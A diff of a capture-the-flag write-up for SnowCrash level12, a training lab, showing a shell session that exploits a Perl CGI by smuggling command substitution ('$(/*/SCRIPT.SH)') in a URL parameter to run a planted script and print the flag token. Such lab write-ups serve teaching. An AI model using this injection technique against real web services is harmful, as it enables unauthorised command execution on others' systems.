@@ -1,12 +1,12 @@
-there is a file in /var/www/level12
-
-there is a service from apache running on port 80
-
-`curl 'http://10.12.248.115:4646/level12.pl?x=$(/*/SCRIPT.SH)'`
-
-`getflag > /tmp/file`
-
 # Abstract
+
+```shell
+level12@SnowCrash:~$ echo "getflag > /tmp/file" > /tmp/SCRIPT.SH
+level12@SnowCrash:~$ chmod 777 /tmp/SCRIPT.SH
+level12@SnowCrash:~$ curl 'http://localhost:4646/level12.pl?x=$(/*/SCRIPT.SH)'
+level12@SnowCrash:~$ cat /tmp/file
+Check flag.Here is your token : g1qKMiRpXf53AWhDaU7FEkczr
+```
 
 ***
 
